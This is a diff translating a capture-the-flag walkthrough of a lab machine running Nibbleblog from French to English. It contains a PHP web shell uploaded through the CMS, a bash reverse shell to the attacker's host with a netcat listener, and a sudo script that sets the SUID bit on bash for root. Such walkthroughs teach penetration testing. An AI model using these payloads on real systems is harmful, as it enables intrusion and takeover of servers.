@@ -33,21 +33,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2559).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2560).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.75 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.75 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2561).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (22,80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (22.80)
 
 <figure><img src="../../../.gitbook/assets/image (2562).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80 10.10.10.75 -oN targeted
@@ -75,7 +75,7 @@ nmap -sCV -p22,80 10.10.10.75 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2564).png" alt=""><figcaption></figcaption></figure>
 
-En inspectant le code source de la page web, nous remarquons la présence d'un répertoire `/nibbleblog`.
+By inspecting the source code of the web page, we notice the presence of a `/nibbleblog` directory.
 
 <figure><img src="../../../.gitbook/assets/image (2565).png" alt=""><figcaption></figcaption></figure>
 
@@ -83,7 +83,7 @@ En inspectant le code source de la page web, nous remarquons la présence d'un r
 
 <figure><img src="../../../.gitbook/assets/image (2566).png" alt=""><figcaption></figcaption></figure>
 
-Le site semble être un CMS appelé Nibbleblog. Nous allons utiliser `gobuster` pour rechercher des répertoires supplémentaires :
+The site appears to be a CMS called Nibbleblog. We'll use `gobuster` to search for additional directories:
 
 ```bash
 gobuster dir -u http://10.10.10.75/nibbleblog/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
@@ -91,32 +91,32 @@ gobuster dir -u http://10.10.10.75/nibbleblog/ -w /usr/share/SecLists/Discovery/
 
 <figure><img src="../../../.gitbook/assets/image (2568).png" alt=""><figcaption></figcaption></figure>
 
-#### Recherche de Fichiers PHP :
+#### PHP File Search:
 
-Lors de la recherche de fichiers PHP, nous trouvons un fichier `admin.php` qui semble correspondre à un panneau d'administration.
+When searching for PHP files we find a `admin.php` file which appears to correspond to an admin panel.
 
 <figure><img src="../../../.gitbook/assets/image (2569).png" alt=""><figcaption></figcaption></figure>
 
-#### Tentative de Connexion avec des Identifiants :
+#### Attempting to Login with Credentials:
 
-Nous tentons de nous connecter avec les identifiants suivants :
+We are trying to connect with the following credentials:
 
 * **Utilisateur** : admin
-* **Mot de passe** : nibbles
+* **Password**: nibbles
 
 <figure><img src="../../../.gitbook/assets/image (2570).png" alt=""><figcaption></figcaption></figure>
 
-Cela fonctionne et nous accédons à l'interface d'administration.
+It works and we access the administration interface.
 
 <figure><img src="../../../.gitbook/assets/image (2571).png" alt=""><figcaption></figcaption></figure>
 
 ## Vulnerability Nibbleblog - File Upload
 
-Nous découvrons une fonctionnalité permettant de télécharger des images :
+We discover a functionality allowing you to download images:
 
 <figure><img src="../../../.gitbook/assets/image (2572).png" alt=""><figcaption></figcaption></figure>
 
-Nous allons créer un fichier `cmd.php` avec le code suivant pour permettre l'exécution de commandes
+We will create a `cmd.php` file with the following code to allow command execution
 
 ```bash
 <?php
@@ -124,26 +124,26 @@ echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
 ?>
 ```
 
-Le fichier sera téléchargé dans le répertoire `content`, où nous trouvons un sous-dossier `private` contenant des plugins.
+The file will be downloaded to the `content` directory, where we find a `private` subfolder containing plugins.
 
 <figure><img src="../../../.gitbook/assets/{F479214E-BF39-4E2F-9C58-080BA47992C4}.png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution de Commandes via l'Upload de Fichier :
+#### Executing Commands via File Upload:
 
-Grâce au paramètre `cmd`, nous pouvons exécuter des commandes. Par exemple, nous utilisons l'URL suivante pour obtenir des informations sur l'ID du système :
+Thanks to the `cmd` parameter we can execute commands. For example, we use the following URL to get system ID information:
 
 <pre class="language-bash"><code class="lang-bash"><strong>/image.php?cmd=id
 </strong></code></pre>
 
 <figure><img src="../../../.gitbook/assets/{5D5A12A0-9B61-4593-B3A1-6DECFA728518}.png" alt=""><figcaption></figcaption></figure>
 
-Nous obtenons un accès au serveur via un reverse shell. Nous mettons notre machine en écoute sur le port 443 :
+We gain access to the server via a reverse shell. We listen to our machine on port 443:
 
 ```bash
 nc -nlvp 443
 ```
 
-Puis, nous exécutons le reverse shell sur la machine cible :
+Then, we run the reverse shell on the target machine:
 
 ```bash
 bash -c "bash -i >%26 /dev/tcp/10.10.14.7/443 0>%261"
@@ -153,7 +153,7 @@ bash -c "bash -i >%26 /dev/tcp/10.10.14.7/443 0>%261"
 
 #### Traitement Terminal :
 
-Dans le terminal, nous effectuons les étapes suivantes pour stabiliser la session :
+In the terminal, we perform the following steps to stabilize the session:
 
 ```bash
 script /dev/null -c bash
@@ -174,11 +174,11 @@ stty rows 44 columns 184
 
 ### Sudo - monitor.sh (no such file)
 
-Nous découvrons une vulnérabilité liée à l'exécution de scripts avec des privilèges sudo.
+We discover a vulnerability related to running scripts with sudo privileges.
 
 <figure><img src="../../../.gitbook/assets/image (2575).png" alt=""><figcaption></figcaption></figure>
 
-Le fichier `monitor.sh` semble être introuvable, mais nous pouvons créer un script qui sera exécuté en tant que root. Nous commençons par créer les répertoires nécessaires :
+The `monitor.sh` file appears to be nowhere to be found, but we can create a script that will run as root. We start by creating the necessary directories:
 
 ```bash
 cd /home/nibbler
@@ -188,19 +188,19 @@ mkdir stuff
 cd !$
 ```
 
-Nous y plaçons le fichier `monitor.sh` avec le contenu suivant :
+We place the `monitor.sh` file there with the following content:
 
 ```bash
 chmod u+s /bin/bash
 ```
 
-Nous exécutons ensuite le script avec les privilèges sudo :
+We then run the script with sudo privileges:
 
 ```bash
 sudo /home/nibbler/personal/stuff/monitor.sh
 ```
 
-Cela permet de modifier les permissions de `/bin/bash` en lui ajoutant le bit SUID. Nous exécutons alors la commande suivante pour obtenir un shell avec des privilèges root :
+This allows you to modify the permissions of `/bin/bash` by adding the SUID bit. We then execute the following command to obtain a shell with root privileges:
 
 ```bash
 bash -p
